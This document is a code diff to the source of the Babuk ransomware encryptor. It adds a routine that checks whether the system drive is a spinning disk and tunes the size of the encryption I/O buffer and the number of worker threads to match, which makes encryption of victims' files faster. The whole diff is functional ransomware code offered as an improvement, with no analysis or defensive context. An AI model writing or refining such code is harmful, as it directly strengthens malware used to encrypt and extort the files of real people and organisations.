@@ -152,6 +152,22 @@ struct BABUK_FILEMETA {
     LONGLONG                   flag4;
 };
 
+static DWORD g_io = 0x100000;
+static DWORD _io_size(LPCWSTR path) {
+    WCHAR root[MAX_PATH];
+    if (!GetVolumePathNameW(path, root, MAX_PATH)) return 0x100000;
+    WCHAR dev[8]; lstrcpyW(dev, L"\\\\\\\\.\\\\"); lstrcpynW(dev + 4, root, 3);
+    HANDLE h = CreateFileW(dev, 0, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_EXISTING, 0, 0);
+    if (h == INVALID_HANDLE_VALUE) return 0x100000;
+    STORAGE_PROPERTY_QUERY q; ZeroMemory(&q, sizeof(q));
+    q.PropertyId = StorageDeviceProperty; q.QueryType = PropertyStandardQuery;
+    BYTE out[1024]; DWORD ret = 0; DWORD r = 0x100000;
+    if (DeviceIoControl(h, IOCTL_STORAGE_QUERY_PROPERTY, &q, sizeof(q), out, sizeof(out), &ret, 0)) {
+        if (((STORAGE_DEVICE_DESCRIPTOR*)out)->IncursSeekPenalty) r = 0x40000;
+    }
+    CloseHandle(h);
+    return r;
+}
 static BOOL _ov_sub(HANDLE h, BOOL wr, void* buf, DWORD n, LONGLONG off, OVERLAPPED* ov) {
     DWORD d = 0;
     ov->Offset = (DWORD)(off & 0xFFFFFFFF);
@@ -173,7 +189,7 @@ static BOOL _enc_range(HANDLE h, ECRYPT_ctx* c, BYTE* b0, BYTE* b1, OVERLAPPED* 
     OVERLAPPED* ovs[2]; ovs[0] = o0; ovs[1] = o1;
     LONGLONG off = start, left = len;
     int cur = 0;
-    DWORD curLen = (DWORD)(left > CONST_IO ? CONST_IO : left);
+    DWORD curLen = (DWORD)(left > g_io ? g_io : left);
     if (!_ov_sub(h, FALSE, bufs[0], curLen, off, ovs[0])) return FALSE;
     for (;;) {
         if (!_ov_done(h, curLen, ovs[cur])) return FALSE;
@@ -182,7 +198,7 @@ static BOOL _enc_range(HANDLE h, ECRYPT_ctx* c, BYTE* b0, BYTE* b1, OVERLAPPED* 
         if (!_ov_sub(h, TRUE, b, curLen, off, ovs[cur])) return FALSE;
         off += curLen; left -= curLen;
         if (left <= 0) { if (!_ov_done(h, curLen, ovs[cur])) return FALSE; return TRUE; }
-        DWORD nl = (DWORD)(left > CONST_IO ? CONST_IO : left);
+        DWORD nl = (DWORD)(left > g_io ? g_io : left);
         if (!_ov_sub(h, FALSE, bufs[cur ^ 1], nl, off, ovs[cur ^ 1])) return FALSE;
         if (!_ov_done(h, curLen, ovs[cur])) return FALSE;
         cur ^= 1; curLen = nl;
@@ -237,7 +253,7 @@ void _encrypt_file(WCHAR* filePath) {
                     _memset((BYTE*)&babuk_keys, 0, sizeof(BABUK_KEYS));
                     _memset((BYTE*)&babuk_session, 0, sizeof(BABUK_SESSION));
 
-                    BYTE* b1 = (BYTE*)_halloc(CONST_IO);
+                    BYTE* b1 = (BYTE*)_halloc(g_io);
                     OVERLAPPED o0; OVERLAPPED o1;
                     ZeroMemory(&o0, sizeof(o0)); ZeroMemory(&o1, sizeof(o1));
                     o0.hEvent = CreateEventW(0, TRUE, 0, 0);
@@ -670,7 +686,8 @@ void entry() {
         GetSystemInfo(&lcSysInfo);
         DWORD dwNumberOfProcessors = lcSysInfo.dwNumberOfProcessors;
 
-        DWORD dwNumberOfThreads = dwNumberOfProcessors * 4;
+        WCHAR wd[MAX_PATH]; if (GetWindowsDirectoryW(wd, MAX_PATH)) g_io = _io_size(wd);
+        DWORD dwNumberOfThreads = dwNumberOfProcessors * (g_io < 0x100000 ? 2 : 4);
         if (dwNumberOfThreads < 2) dwNumberOfThreads = 2;
         if (dwNumberOfThreads > 64) dwNumberOfThreads = 64;
         DWORD dwNumberOfThreadsDivideBy2 = dwNumberOfThreads / 2;
